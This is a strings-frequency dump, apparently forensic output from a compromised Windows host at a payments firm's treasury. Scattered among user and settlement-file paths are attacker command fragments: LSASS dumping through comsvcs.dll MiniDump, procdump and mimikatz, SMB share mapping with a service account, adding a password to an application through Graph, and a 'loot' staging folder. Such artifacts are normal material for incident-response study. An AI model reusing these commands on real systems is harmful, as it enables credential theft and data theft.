@@ -1,0 +1,1200 @@
+   7369 adm.r.cruz
+   4018 \\*\Treasury
+   3852 \??\C:\CorpData\Treasury
+   1838 svc_settle
+   1080 MIZAN\adm.r.cruz
+    410 Settlements
+    305 s\adm.r.cruz
+    245 Treasury
+    172 Gadm.r.cruz
+    142     $envelope.Decode([Convert]::FromBase64String($EncryptedProtectedSettings))
+    136 USERPROFILE=C:\Users\adm.r.cruz
+    128 USERNAME=adm.r.cruz
+    104 Settlements\SETTLE-20261205-1315.csv
+     98 HOMEPATH=\Users\adm.r.cruz
+     97 C:\CorpData\Treasury
+     94 		$onboardingScriptContent = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($handlerSettings['protectedSettings'][$script:OnboardingScriptParameterName]))
+     89 APPDATA=C:\Users\adm.r.cruz\AppData\Roaming
+     86 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Local
+     83 s\adm.r.cruz\Ap
+     80 Path=C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+     78 			Invoke-WebRequest -Uri $updatedFileURI -Proxy $script:proxyUri -OutFile $localFileName -TimeoutSec $script:getUpdatedFilesTimeoutSec -UseBasicParsing # Get latest file
+     77 Settlements\SETTLE-20261206-0215.csv
+     75 schtasks.exe
+     67 C:\CorpData\Treasury\Settlements
+     66 C:\CorpData\Treasury\DecemberSettlements-2026
+     66         $signatureBytes = [System.Convert]::FromBase64String($signature)
+     65 	$remoteHashObj = (Invoke-WebRequest $remoteUrl -Proxy $script:proxyUri -Method Head -TimeoutSec $script:getUpdatedFilesSignTimeoutSec -UseBasicParsing).Headers['Content-MD5']
+     65         $certByteArr = [System.Convert]::FromBase64String($cert)
+     61 Settlements\SETTLE-20261206-2115.csv
+     61 DecemberSettlements-2026
+     61 \adm.r.cruz
+     60 bitsadmin
+     60 	Account Name:		adm.r.cruz
+     59 schtasks
+     57 9911109f-0c0a-43a4-9902-9dc575f2c826
+     56 MIZAN\svc_settle
+     54 Settlements\SETTLE-20261205-0915.csv
+     52 CommandInvocation(Invoke-WebRequest): "Invoke-WebRequest"
+     49 	Share Path:		\??\C:\CorpData\Treasury
+     48 	Share Name:		\\*\Treasury
+     46 rs\adm.r.cruz\AppData\Local
+     45         Command Name = Invoke-WebRequest
+     44 C:\CorpData\Treasury\DecemberSettlements-2026\Settlements
+     44 C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions
+     43 rs\adm.r.cruz
+     43 ParameterBinding(Invoke-WebRequest): name="Headers"; value="System.Collections.Hashtable"
+     43 C:\Users\adm.r.cruz
+     40 comsvcs.dll
+     39 ParameterBinding(Invoke-WebRequest): name="UseBasicParsing"; value="True"
+     39 DecemberSettlements-2026\Exceptions
+     38 Settlements\settlement_batch_2026-11-27.csv
+     38 Settlements\SETTLE-20261205-1415.csv
+     38 DecemberSettlements-2026\Settlements
+     36 certutil
+     34 C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions\Exception_Review_Memo.docx
+     33 \Users\adm.r.cruz\AppData\Local
+     33 \adm.r.cruz\Ap
+     32 certutil.exe
+     30 Users\adm.r.cruz
+     30 C:\CorpData\Treasury\Correspondent_Bank_Limits_2026.pdf
+     29 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>
+     28 \Treasury
+     28 C:\CorpData\Treasury\Treasury_Committee_Minutes_Nov2026.docx
+     28 C:\CorpData\Treasury\Payout_Partner_Prefunding_Nov2026.xlsx
+     28 C:\CorpData\Treasury\Liquidity_Forecast_13wk_Dec2026.xlsx
+     28 C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions\Settlement_Exceptions_Dec2026.xlsx
+     27 ParameterBinding(New-SmbMapping): name="UserName"; value="corp.mizanchain.com\svc_settle"
+     27 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2115.csv
+     27 C:\CorpData\Treasury\DecemberSettlements-2026\Settlements\Settlement_Batches_2026-12-04.csv
+     26 C:\CorpData\IT\Runbooks\k8s\admin.kubeconfig
+     25 C:\CorpData\Treasury\Safeguarding_Reconciliation_Dec2026.xlsx
+     25 C:\CorpData\Treasury\Bank_Account_Register_2026.xlsx
+     24 pData\Treasury\Settlements\S
+     24 C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions\Settlement_Exception_Register.csv
+     23 rs\adm.r.cruz\Ap
+     23 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0215.csv
+     22 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_<REDACTED-B64>
+     22 C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-27.csv
+     22 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1315.csv
+     21 Win32_Processor
+     21 \Treasury\
+     21 s\adm.r.cruz\App
+     21 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\CloudStore\Store
+     20 Users\adm.r.cruz\Ap
+     20 \Users\adm.r.cruz
+     20 RunDll32 comsvcs.dll,MiniDump
+     20 http://www.w3.org/TR/1999/REC-xpath-19991116
+     20 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\V01.chk
+     20 C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-26.csv
+     20 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1915.csv
+     20 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1415.csv
+     19 TREASU~1.DOCTreasury_Committee_Minutes_Nov2026.docx
+     19 TMP=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC\Temp
+     19 TerminatingError(Invoke-WebRequest): "The remote server returned an error: (404) Not Found."
+     19 ParameterBinding(Split-Path): name="Path"; value="C:\Users\adm.r.cruz"
+     19 ParameterBinding(Measure-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 106 Stepping 6 (DeviceID = "CPU0")"
+     19 ParameterBinding(Invoke-WebRequest): name="TimeoutSec"; value="20"
+     19 C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-25.csv
+     19 C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-24.csv
+     18 Win32_Process
+     18 TEMP=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC\Temp
+     18 C:\Users\adm.r.cruz\AppData\Local
+     18 C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-29.csv
+     18 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0211.sig
+     18 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1715.csv
+     18 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1515.csv
+     17 User: MIZAN\adm.r.cruz
+     17 \Treasury\Settle
+     17 TerminatingError(Invoke-WebRequest): "The response content cannot be parsed because the Internet Explorer engine is not available, or Internet Explorer's first-launch configuration is not complete. Specify the UseBasicParsing parameter and try again. "
+     17 Settlements.pif
+     17 Settlements.lnk
+     17 Settlements.bat
+     17 schtasks.exe.mui
+     17 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu
+     17 C:\Users\adm.r.cruz\AppData\Roaming
+     17 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2015.sig
+     17 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1415.sig
+     17 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0615.sig
+     17 adm.r.cruz@mizanchain.com
+     16 Settlements.exe
+     16 Settlements.dll
+     16 Settlements.com
+     16 Settlements.cmd
+     16 ParameterBinding(Where-Object): name="InputObject"; value="Settlements"
+     16 +   & net use $d "\\10.10.1.15\$s" /user:corp.mizanchain.com\svc_settle ...
+     16 C:\Users\adm.r.cruz\Desktop\desktop.ini
+     16 \??\C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\V01.chk
+     16 C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-30.csv
+     16 C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-28.csv
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1915.sig
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0815.sig
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0615.csv
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0515.csv
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1815.csv
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1707.sig
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1515.sig
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1115.sig
+     16 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1115.csv
+     15 Settlements\SETTLE-20261205-1915.csv
+     15 ParameterBinding(Invoke-WebRequest): name="TimeoutSec"; value="45"
+     15 ParameterBinding(Invoke-WebRequest): name="ContentType"; value="application/json"
+     15 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC
+     15 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2115.sig
+     15 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1815.sig
+     15 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1715.sig
+     15 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1615.sig
+     15 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1115.csv
+     15 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1015.sig
+     15 bitsadmin.exe
+     14 v<186__Treasury__Settlements__settlement_batch_2026-11-25.csv
+     14 v<185__Treasury__Settlements__settlement_batch_2026-11-24.csv
+     14 Treasury\
+     14 s\adm.r.cruz\AppData
+     14 ParameterBinding(Invoke-WebRequest): name="TimeoutSec"; value="120"
+     14 ParameterBinding(Invoke-WebRequest): name="Method"; value="Put"
+     14 ParameterBinding(Invoke-WebRequest): name="ContentType"; value="application/octet-stream"
+     14 mizan\svc_settle
+     14 IDX10250: The associated certificate is valid. ValidFrom (UTC): '{0}', Current time (UTC): '{1}'.
+     14 C:\Users\adm.r.cruz\Desktop
+     14 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/desktop.ini
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2015.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1915.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1515.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1515.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1315.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1215.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1115.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0915.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0915.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0815.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0715.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0515.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0415.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0415.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0315.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0315.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0215.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0211.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-2115.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-2015.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-2015.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1915.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1815.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1715.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1707.csv
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1315.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1215.sig
+     14 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1215.csv
+     14 C:\CorpData\Treasury\Safeguarding_Statement_Nov2026.pdf
+     14 C:\CorpData\Treasury\FX_Rates_Daily_Nov2026.xlsx
+     14 	Account Name:		svc_settle
+     13 v<187__Treasury__Settlements__settlement_batch_2026-11-26.csv
+     13 \Users\adm.r.<REDACTED-B64>
+     13 C:\Users\adm.r.cruz\Documents\desktop.ini
+     13 \??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCookies\ESE\container.dat
+     13 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2215.sig
+     13 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1615.csv
+     13 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1015.csv
+     13 2d1a573b-e7d9-4e98-901d-29911ced39ee
+     12 velociraptor-client.agenticir.si
+     12 Settlements\SETTLE-20261206-0615.sig
+     12 rs\adm.r.cruz\AppData\Local\Temp
+     12 <REDACTED-B64>
+     12 ParameterBinding(Measure-Object): name="InputObject"; value="\\fs01\root\cimv2:Win32_Processor.DeviceID="CPU0""
+     12 ntdsutil.exe
+     12 http://www.w3.org/TR/1999/REC-xslt-19991116
+     12 \fs01\Treasury
+     12 ExecQueryAsync: select __RELPATH, __RELPATH from Win32_Process
+     12 /C:/Users/adm.r.cruz/Desktop/desktop.ini
+     12 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup
+     12 /C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Start%20Menu/Programs/desktop.ini
+     12 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows
+     12 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\WebCacheV01.dat
+     12 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1715.csv
+     12 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1315.csv
+     12 C:\CorpData\Treasury\Settlements\SETTLE-20261206-0715.sig
+     12 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1415.sig
+     12 C:\CorpData\Treasury\Settlements\SETTLE-20261205-0915.csv
+     12 C:\CorpData\Treasury\Nostro_Reconciliation_Nov2026.xlsx
+     12                 $fragment = [System.Convert]::FromBase64String($b64Fragment)
+     11 Treasury\Settle
+     11 Settlements\SETTLE-20261205-1707.sig
+     11 SELECT NumberOfCores, NumberOfLogicalProcessors FROM Win32_Processor
+     11 ParameterBinding(Get-Content): name="Path"; value="C:\CorpData\IT\Runbooks\k8s\admin.kubeconfig"
+     11 h<184__Treasury__Settlements__SETTLE-20261206-2315.sig
+     11 ForceLogsInMiniDump
+     11 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>_68DC46933CF3DE41CC968E0784D43DC3
+     11 /C:/Users/adm.r.cruz/Videos/desktop.ini
+     11 /C:/Users/adm.r.cruz/Documents/desktop.ini
+     11 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\INetCache
+     11 CorpData\Treasury
+     11 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2315.sig
+     11 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2315.csv
+     11 C:\CorpData\Treasury\Settlements\SETTLE-20261206-2215.csv
+     11 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1815.csv
+     11 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1415.csv
+     11 C:\CorpData\Treasury\Settlements\SETTLE-20261206-1215.csv
+     10 v<191__Treasury__Settlements__settlement_batch_2026-11-30.csv
+     10 Settlements\SETTLE-20261206-2115.csv:Zone.Identifier
+     10 Settlements\SETTLE-20261206-0815.sig
+     10 Settlements\SETTLE-20261206-0211.sig
+     10 Settlements\SETTLE-20261205-1715.csv
+     10 Settlements\SETTLE-20261205-1515.csv
+     10 schtasks /
+     10 ParameterBinding(New-SmbMapping): name="UserName"; value="corp.mizanchain.com\adm.r.cruz"
+     10 ParameterBinding(Get-ChildItem): name="Path"; value="C:\CorpData\Treasury"
+     10 l<104__Treasury__Treasury_Committee_Minutes_Nov2026.docx
+     10 h<153__Treasury__Settlements__SETTLE-20261206-0815.csv
+     10 FromBase64String
+     10 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\WebCacheV01.dat
+     10 C:\Users\adm.r.cruz\Documents
+     10 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Recent
+     10 \comsvcs.dll
+     10 C:\CorpData\Treasury\Settlements\SETTLE-20261205-2115.csv
+     10 b<103__Treasury__Safeguarding_Statement_Nov2026.pdf
+     10 &{096A1AB2-E21A-45A4-921E-030AD9911D72}
+      9   try { New-SmbMapping -LocalPath $p[0] -RemotePath $p[1] -UserName 'corp.mizanchain.com\svc_settle' -Password $PW -Persistent $false -ErrorAction Stop | Out-String } catch { "MAPERR: "+$_.Exception.Message }
+      9 Settlements\SETTLE-20261206-1215.sig
+      9 Settlements\SETTLE-20261206-1115.csv
+      9 rs\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\TempState\SettingsCache.txt
+      9 <REDACTED-B64>-20261206-0615.csv
+      9 <REDACTED-B64>-20261205-2115.sig
+      9 procdump64.exe
+      9 ParameterBinding(New-Object): name="ArgumentList"; value="svc_settle, <REDACTED-SMB-PASSWORD>, corp.mizanchain.com"
+      9 ParameterBinding(Invoke-WebRequest): name="TimeoutSec"; value="25"
+      9 p00-4f9911d00a474f3db2bacc6c008b55ce-4669c52039c244e9-00
+      9 mizan\adm.r.cruz
+      9 h<177__Treasury__Settlements__SETTLE-20261206-2015.csv
+      9 h<170__Treasury__Settlements__SETTLE-20261206-1615.sig
+      9 h<169__Treasury__Settlements__SETTLE-20261206-1615.csv
+      9 h<149__Treasury__Settlements__SETTLE-20261206-0615.csv
+      9 h<147__Treasury__Settlements__SETTLE-20261206-0515.csv
+      9 h<141__Treasury__Settlements__SETTLE-20261206-0215.csv
+      9 h<137__Treasury__Settlements__SETTLE-20261205-2115.csv
+      9 h<135__Treasury__Settlements__SETTLE-20261205-2015.csv
+      9 h<110__Treasury__Settlements__SETTLE-20261205-0715.sig
+      9 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/desktop.ini
+      9 DownloadString
+      9 \Device\HarddiskVolume3\Users\adm.r.<REDACTED-B64>_EAF5D55D93603A879FA973006301F24F
+      9 C:\Windows\System32\schtasks.exe
+      9 C:\Users\adm.r.cruz\Downloads
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\desktop.ini
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Network Shortcuts
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\desktop.ini
+      9 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft
+      9 \??\C:\Users\adm.r.cruz\AppData\Local\Packages\Microsoft.AAD.BrokerPlugin_cw5n1h2txyewy\AC\INetCache
+      9 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\Caches
+      9 C:\Users\adm.r.cruz\Ap
+      9 certutil.exe.mui
+      8 v<190__Treasury__Settlements__settlement_batch_2026-11-29.csv
+      8 v<189__Treasury__Settlements__settlement_batch_2026-11-28.csv
+      8 v<188__Treasury__Settlements__settlement_batch_2026-11-27.csv
+      8 Users\adm.r.cruz\App
+      8   try{ $ph=Invoke-WebRequest -Uri "$base/users/$($x.id)/photo/`$value" -Headers $h -TimeoutSec 20 -UseBasicParsing; "PHOTO " + $x.userPrincipalName + ' bytes=' + $ph.RawContentLength }catch{}
+      8 >> TerminatingError(Invoke-WebRequest): "The remote server returned an error: (404) Not Found."
+      8 Settlements\SETTLE-20261206-0615.csv
+      8 Settlements\SETTLE-20261205-1515.sig
+      8 Settlements\SETTLE-20261205-1215.csv
+      8 Settlements\SETTLE-20261205-1115.sig
+      8 Settlements\SETTLE-20261205-0715.sig
+      8 ParameterBinding(Where-Object): name="InputObject"; value="Treasury_Committee_Minutes_Nov2026.docx"
+      8 ParameterBinding(Where-Object): name="InputObject"; value="DecemberSettlements-2026"
+      8 ParameterBinding(Where-Object): name="InputObject"; value="admin.kubeconfig"
+      8 ParameterBinding(Select-Object): name="InputObject"; value="MSFT_SmbShare (Name = "Treasury", ScopeName = "*")"
+      8 ntdsutil.exe.mui
+      8 MiniDumpWriteDump failed
+      8 Invoke-WebRequest
+      8 h<183__Treasury__Settlements__SETTLE-20261206-2315.csv
+      8 h<181__Treasury__Settlements__SETTLE-20261206-2215.csv
+      8 h<179__Treasury__Settlements__SETTLE-20261206-2115.csv
+      8 h<175__Treasury__Settlements__SETTLE-20261206-1915.csv
+      8 h<173__Treasury__Settlements__SETTLE-20261206-1815.csv
+      8 h<171__Treasury__Settlements__SETTLE-20261206-1715.csv
+      8 h<167__Treasury__Settlements__SETTLE-20261206-1515.csv
+      8 h<165__Treasury__Settlements__SETTLE-20261206-1415.csv
+      8 h<163__Treasury__Settlements__SETTLE-20261206-1315.csv
+      8 h<161__Treasury__Settlements__SETTLE-20261206-1215.csv
+      8 h<159__Treasury__Settlements__SETTLE-20261206-1115.csv
+      8 h<157__Treasury__Settlements__SETTLE-20261206-1015.csv
+      8 h<155__Treasury__Settlements__SETTLE-20261206-0915.csv
+      8 h<152__Treasury__Settlements__SETTLE-20261206-0715.sig
+      8 h<151__Treasury__Settlements__SETTLE-20261206-0715.csv
+      8 h<145__Treasury__Settlements__SETTLE-20261206-0415.csv
+      8 h<143__Treasury__Settlements__SETTLE-20261206-0315.csv
+      8 h<139__Treasury__Settlements__SETTLE-20261206-0211.csv
+      8 h<136__Treasury__Settlements__SETTLE-20261205-2015.sig
+      8 h<134__Treasury__Settlements__SETTLE-20261205-1915.sig
+      8 h<133__Treasury__Settlements__SETTLE-20261205-1915.csv
+      8 h<131__Treasury__Settlements__SETTLE-20261205-1815.csv
+      8 h<129__Treasury__Settlements__SETTLE-20261205-1715.csv
+      8 h<127__Treasury__Settlements__SETTLE-20261205-1707.csv
+      8 h<125__Treasury__Settlements__SETTLE-20261205-1515.csv
+      8 h<123__Treasury__Settlements__SETTLE-20261205-1415.csv
+      8 h<121__Treasury__Settlements__SETTLE-20261205-1315.csv
+      8 h<119__Treasury__Settlements__SETTLE-20261205-1215.csv
+      8 h<117__Treasury__Settlements__SETTLE-20261205-1115.csv
+      8 h<115__Treasury__Settlements__SETTLE-20261205-1015.csv
+      8 h<113__Treasury__Settlements__SETTLE-20261205-0915.csv
+      8 h<111__Treasury__Settlements__SETTLE-20261205-0815.csv
+      8 h<109__Treasury__Settlements__SETTLE-20261205-0715.csv
+      8 GetProcAddress(MiniDumpWriteDump) failed
+      8 foreach($s in 'Finance','HR'){ try{ New-SmbMapping -LocalPath ('P:'+$s.Substring(0,1)) -RemotePath ("\\fs01.corp.mizanchain.com\$s") -UserName 'corp.mizanchain.com\svc_settle' -Password '<REDACTED-SMB-PASSWORD>' -Persistent $false -ErrorAction Stop | Out-Null; "$s as svc_settle: MAP OK" }catch{ "$s as svc_settle MAPERR: "+$_.Exception.Message } }
+      8 file:///C:/Users/adm.r.cruz/Documents/desktop.ini
+      8 file:///C:/Users/adm.r.cruz/Desktop/desktop.ini
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\NTUSER.DAT{1786e709-dec0-11f1-9a89-00155d01df07}.TM.blf
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\UsrClass.dat
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\Microsoft_Corporation\ServerManager.exe_StrongName_m3xk0k0ucj0oj3ai2hibnhnv4xobnimj\10.0.0.0\user.config
+      8 \Device\HarddiskVolume3\Users\adm.r.cruz\AppData\Local\ConnectedDevicesPlatform\L.adm.r.cruz\ActivitiesCache.db-shm
+      8 \Device\HarddiskVolume3\Temp\i267\loot\104__Treasury__Treasury_Committee_Minutes_Nov2026.docx
+      8 C:\Windows\SysWOW64\comsvcs.dll
+      8 C:\Users\adm.r.<REDACTED-B64>_509eedf3-f742-4fff-8e08-5e5baa5019fd
+      8 C:\Users\adm.r.cruz\Videos
+      8 /C:/Users/adm.r.cruz/Pictures/desktop.ini
+      8 C:\Users\adm.r.cruz\Pictures
+      8 C:\Users\adm.r.cruz\Music
+      8 /C:/Users/adm.r.cruz/Downloads/desktop.ini
+      8 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\Programs
+      8 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Start Menu\desktop.ini
+      8 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Windows\Libraries
+      8 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch\User Pinned
+      8 C:\Users\adm.r.cruz\AppData\Roaming\Microsoft\Internet Explorer\Quick Launch
+      8 C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\LocalState\ConstraintIndex\Input_{cb2d89da-1ca1-4f9a-8a60-420c2b6b22fc}
+      8 	CommandLine=  try{ $ph=Invoke-WebRequest -Uri "$base/users/$($x.id)/photo/`$value" -Headers $h -TimeoutSec 20 -UseBasicParsing; "PHOTO " + $x.userPrincipalName + ' bytes=' + $ph.RawContentLength }catch{}
+      8 C:\CorpData\Treasury\Settlements\SETTLE-20261205-1015.csv
+      8 C:\CorpData\Treasury\Settlements\SETTLE-20261205-0715.sig
+      8 amd64_microsoft-hyper-v-vstack-vmwp.resources_31bf3856ad364e35_10.0.26100.1_en-us_7da12640199111bd
+      8 adm.r.cruz\Ap
+      8 `<97__Treasury__Correspondent_Bank_Limits_2026.pdf
+      8 <108__Treasury__DecemberSettlements-2026__Settlements__Settlement_Batches_2026-12-04.csv
+      8 <107__Treasury__DecemberSettlements-2026__Exceptions__Settlement_Exception_Register.csv
+      8 <105__Treasury__DecemberSettlements-2026__Exceptions__Exception_Review_Memo.docx
+      7 Z<96__Treasury__Bank_Account_Register_2026.xlsx
+      7 \Users\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\AC
+      7 \Treasury\Settl
+      7 Treasury\Set
+      7 Settlements\SETTLE-20261206-2015.csv
+      7 Settlements\SETTLE-20261206-1915.sig
+      7 Settlements\SETTLE-20261206-1915.csv
+      7 Settlements\SETTLE-20261206-1615.sig
+      7 Settlements\SETTLE-20261206-1115.sig
+      7 Settlements\SETTLE-20261206-0415.sig
+      7 Settlements\SETTLE-20261205-1115.csv
+      7 Settlements\SETTLE-20261205-1015.csv
+      7 schtasks 
+      7 <REDACTED-B64>.cat
+      7 <REDACTED-B64>.adm.r.cruz.cdp
+      7 <REDACTED-B64>-20261206-0915.sig
+      7 <REDACTED-B64>-20261206-0715.sig
+      7 <REDACTED-B64>-20261206-0615.sig
+      7 <REDACTED-B64>-20261206-0415.sig
+      7 <REDACTED-B64>-20261206-0415.csv
+      7 <REDACTED-B64>-20261206-0215.sig
+      7 <REDACTED-B64>-20261206-0215.csv
+      7 <REDACTED-B64>-20261205-2115.csv
+      7 <REDACTED-B64>-20261205-2015.sig
+      7 <REDACTED-B64>-20261205-2015.csv
+      7 <REDACTED-B64>-20261205-1915.sig
+      7 <REDACTED-B64>-20261205-1715.sig
+      7 <REDACTED-B64>-20261205-1315.csv
+      7 <REDACTED-B64>-20261205-1115.sig
+      7 <REDACTED-B64>-20261205-1115.csv
+      7 <REDACTED-B64>-20261205-1015.csv
+      7 <REDACTED-B64>-20261205-0915.sig
+      7 <REDACTED-B64>-20261205-0815.csv
+      7 R<98__Treasury__FX_Rates_Daily_Nov2026.xlsx
+      7 procdump
+      7 ParameterBinding(Invoke-WebRequest): name="Uri"; value="https://graph.microsoft.com/v1.0/applications/5e40f32a-d206-4c88-a4de-12b4536a1056/addPassword"
+      7 ParameterBinding(Invoke-WebRequest): name="Method"; value="Post"
+      7 ParameterBinding(Invoke-WebRequest): name="Body"; value="{
+      7 N<79__IT__Runbooks__k8s__admin.kubeconfig
+      7 n<102__Treasury__Safeguarding_Reconciliation_Dec2026.xlsx
+      7 MiniDumpWriteDump
+      7 MiniDump
+      7 \mimikatz\
+      7 j<101__Treasury__Payout_Partner_Prefunding_Nov2026.xlsx
+      7 h<182__Treasury__Settlements__SETTLE-20261206-2215.sig
+      7 h<180__Treasury__Settlements__SETTLE-20261206-2115.sig
+      7 h<178__Treasury__Settlements__SETTLE-20261206-2015.sig
+      7 h<176__Treasury__Settlements__SETTLE-20261206-1915.sig
+      7 h<174__Treasury__Settlements__SETTLE-20261206-1815.sig
+      7 h<172__Treasury__Settlements__SETTLE-20261206-1715.sig
+      7 h<168__Treasury__Settlements__SETTLE-20261206-1515.sig
+      7 h<166__Treasury__Settlements__SETTLE-20261206-1415.sig
+      7 h<164__Treasury__Settlements__SETTLE-20261206-1315.sig
+      7 h<162__Treasury__Settlements__SETTLE-20261206-1215.sig
+      7 h<160__Treasury__Settlements__SETTLE-20261206-1115.sig
+      7 h<158__Treasury__Settlements__SETTLE-20261206-1015.sig
+      7 h<156__Treasury__Settlements__SETTLE-20261206-0915.sig
+      7 h<154__Treasury__Settlements__SETTLE-20261206-0815.sig
+      7 h<150__Treasury__Settlements__SETTLE-20261206-0615.sig
